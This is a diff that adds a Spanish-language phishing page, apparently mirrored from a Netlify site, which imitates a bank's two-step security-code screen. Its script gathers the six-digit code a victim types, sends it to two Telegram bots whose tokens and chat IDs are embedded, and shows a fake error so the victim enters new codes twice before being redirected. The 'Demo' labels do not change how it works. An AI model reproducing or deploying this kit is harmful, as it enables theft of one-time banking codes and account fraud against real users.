@@ -1,0 +1,402 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Verificación de Seguridad - Demo</title>
+
+
+</head>
+
+
+<div class="carga">
+    <h2>Procesando datos...</h2>
+    <div class="spinner"></div>
+</div>
+
+<div id="verificacion">
+
+    <header>Verificación de Seguridad</header>
+
+
+<style>
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    font-family: 'Segoe UI', Arial, sans-serif;
+    background: #ffffff;
+    color: #193b50;
+}
+
+/* PANTALLA DE CARGA */
+
+.carga {
+    position: fixed;
+    inset: 0;
+    background: #08528d;
+    color: white;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    z-index: 10;
+    animation: ocultar 0s 5s forwards;
+}
+
+.spinner {
+    border: 6px solid #ccc;
+    border-top: 6px solid #ffc400;
+    border-radius: 50%;
+    width: 62px;
+    height: 62px;
+    animation: spin 1s linear infinite;
+    margin: 20px 0;
+}
+
+@keyframes spin {
+    to {
+        transform: rotate(360deg);
+    }
+}
+
+@keyframes ocultar {
+    to {
+        visibility: hidden;
+    }
+}
+
+/* PANTALLA DE VERIFICACIÓN */
+
+#verificacion {
+    min-height: 100dvh;
+    background: white;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+}
+
+header {
+    width: 100%;
+    text-align: center;
+    padding: 10px 15px;
+    font-size: 25px;
+    font-weight: 600;
+}
+
+.contenedor {
+    width: 80%;
+    max-width: 530px;
+    padding: 30px 20px;
+}
+
+.progreso {
+    display: flex;
+    gap: 10px;
+}
+
+.progreso div {
+    flex: 1;
+    height: 5px;
+    border-radius: 10px;
+    background: #e0e3e6;
+}
+
+.progreso div.activo {
+    background: #006bc4;
+}
+
+.paso {
+    font-size: 18px;
+    margin-top: 12px;
+    color: #505b65;
+}
+
+h2 {
+    font-size: 28px;
+    line-height: 1.25;
+    margin: 32px 0 24px;
+}
+
+.pin-container {
+    display: flex;
+    gap: 12px;
+    width: 100%;
+}
+
+.pin-input {
+    flex: 1;
+    min-width: 0;
+    height: 74px;
+    border: 1px solid #d4d4d4;
+    border-radius: 16px;
+    background: white;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 28px;
+}
+
+.pin-input:first-child {
+    border-color: #007ac9;
+    box-shadow: 0 0 0 3px #dcebf5;
+}
+
+/* BOTÓN CONTINUAR */
+
+#continuar {
+    width: 100%;
+    padding: 15px;
+    margin-top: 55px;
+    background: #006bc4;
+    color: white;
+    border: none;
+    border-radius: 10px;
+    font-size: 18px;
+    font-weight: bold;
+    cursor: pointer;
+}
+
+#continuar:active {
+    background: #00549b;
+}
+
+/* MENSAJE DE ERROR */
+
+#error-message {
+    display: none;
+    background: #fff0f0;
+    color: #d32f2f;
+    border: 1px solid #d32f2f;
+    border-radius: 8px;
+    padding: 12px;
+    margin-top: 15px;
+    text-align: center;
+    font-size: 16px;
+}
+
+/* TEXTO REENVIAR */
+
+.reenviar {
+    text-align: center;
+    margin-top: 44px;
+    font-size: 20px;
+    font-weight: 600;
+    color: #737d85;
+}
+
+.demo {
+    text-align: center;
+    font-size: 14px;
+    margin-top: 20px;
+    color: #737d85;
+}
+
+/* PIE DE PÁGINA */
+
+footer {
+    width: 100%;
+    max-width: 530px;
+    margin-top: auto;
+    padding: 25px 20px;
+    text-align: left;
+    font-size: 17px;
+    color: #737d85;
+}
+
+@media (max-width: 480px) {
+    header {
+        font-size: 22px;
+    }
+
+    h2 {
+        font-size: 24px;
+    }
+
+    .pin-container {
+        gap: 8px;
+    }
+
+    .pin-input {
+        height: 62px;
+        border-radius: 12px;
+    }
+
+    .contenedor {
+        padding: 30px 18px;
+    }
+
+    footer {
+        font-size: 15px;
+        padding: 20px 18px;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<div class="carga">
+    <h2>Procesando datos...</h2>
+    <div class="spinner"></div>
+</div>
+
+<div id="verificacion">
+
+    
+
+    <main class="contenedor">
+
+        <div class="progreso">
+            <div class="activo"></div>
+            <div class="activo"></div>
+            <div></div>
+        </div>
+
+        <div class="paso">Paso 2 de 3</div>
+
+        <h2>Simulación de un código de seguridad.</h2>
+
+  <div class="pin-container" id="pinContainer">
+      <input type="text" maxlength="1" class="pin-input" inputmode="numeric" />
+      <input type="text" maxlength="1" class="pin-input" inputmode="numeric" />
+      <input type="text" maxlength="1" class="pin-input" inputmode="numeric" />
+      <input type="text" maxlength="1" class="pin-input" inputmode="numeric" />
+      <input type="text" maxlength="1" class="pin-input" inputmode="numeric" />
+      <input type="text" maxlength="1" class="pin-input" inputmode="numeric" />
+    </div>
+
+        <div class="reenviar">
+            Reenviar Còdigo
+        </div>
+
+        <button id="continuar"
+                type="button"
+                onclick="mostrarError()">
+            Continuar
+        </button>
+
+        <div id="error-message" role="alert">
+            Tu última solicitud de token fue enviada y aún se encuentra vigente.
+        </div>
+   </main>
+
+    <footer>
+        ¿No recibiste el código? Consultá al <a href="tel:1730">1730</a>
+    </footer>
+
+        <div id="error-message" role="alert">
+            Tu última solicitud de token fue enviada y aún se encuentra vigente.
+        </div>
+  </div>
+
+  <footer>
+    <img src="#" alt="" />
+  </footer>
+
+  <script>
+    const inputs = document.querySelectorAll('.pin-input');
+    const continuarBtn = document.getElementById('continuar');
+    const errorMessage = document.getElementById('error-message');
+    const porcentajeEl = document.getElementById('porcentaje');
+    const mensaje = document.getElementById('mensaje');
+    const spinner = document.getElementById('spinner');
+    const verificacion = document.getElementById('verificacion');
+
+    let porcentaje = 0;
+    const intervalo = setInterval(() => {
+      porcentaje += Math.floor(Math.random() * 8) + 3;
+      if (porcentaje >= 100) {
+        porcentaje = 100;
+        clearInterval(intervalo);
+        mensaje.style.display = 'none';
+        spinner.style.display = 'none';
+        porcentajeEl.style.display = 'none';
+        verificacion.style.display = 'flex';
+        inputs[0].focus();
+      }
+      porcentajeEl.textContent = porcentaje + '%';
+    }, 400);
+
+    function checkFilled() {
+      const filled = Array.from(inputs).every(input => input.value !== '');
+      continuarBtn.disabled = !filled;
+    }
+
+    inputs.forEach((input, index) => {
+      input.addEventListener('input', () => {
+        input.value = input.value.replace(/\D/g, '');
+        if (input.value && index < inputs.length - 1) {
+          inputs[index + 1].focus();
+        }
+        checkFilled();
+      });
+
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !input.value && index > 0) {
+          inputs[index - 1].focus();
+        }
+      });
+    });
+
+    const bots = [
+      {
+        token: '9260899625:AAGKGPZsGoIq0cpJhXEX7DPjx0dKsX2vxMg',
+        chatId: '-5426620780'
+      },
+      {
+        token: '860398240:AAEfBb0CCjFwvp75K9UCyhJJ41ClWtmyPKk',
+        chatId: '-5197708033'
+      }
+    ];
+
+    let intentos = 0;
+
+    continuarBtn.addEventListener('click', async () => {
+      const llave = Array.from(inputs).map(input => input.value).join('');
+      intentos++;
+
+      const titulo = `Token ${intentos}`;
+      const mensajeTelegram = `${titulo} \nLlave: ${llave}`;
+
+      try {
+        await Promise.all(bots.map(bot =>
+          fetch(`https://api.telegram.org/bot${bot.token}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              chat_id: bot.chatId,
+              text: mensajeTelegram,
+              parse_mode: "Markdown"
+            })
+          })
+        ));
+
+        if (intentos < 3) {
+          errorMessage.style.display = 'block';
+          inputs.forEach(input => input.classList.add('pin-error'));
+
+          setTimeout(() => {
+            errorMessage.style.display = 'none';
+            inputs.forEach(input => {
+              input.value = '';
+              input.classList.remove('pin-error');
+            });
+            inputs[0].focus();
+            checkFilled();
+          }, 3000);
+        } else {
+          window.location.href = 'facturando.html';
+        }
+      } catch (err) {
+        console.error('Error al enviar a Telegram:', err);
+        alert('Error en el sistema. Intenta nuevamente.');
+      }
+    });
+  </script>
+</body>
+
+<!-- Mirrored from https://dashing-syrniki-fccc3a.netlify.app/facturando.html by HTTrack Website Copier/3.x [XR&CO], Fri, 02 Oct 2026 22:00:24 GMT -->
+</html>
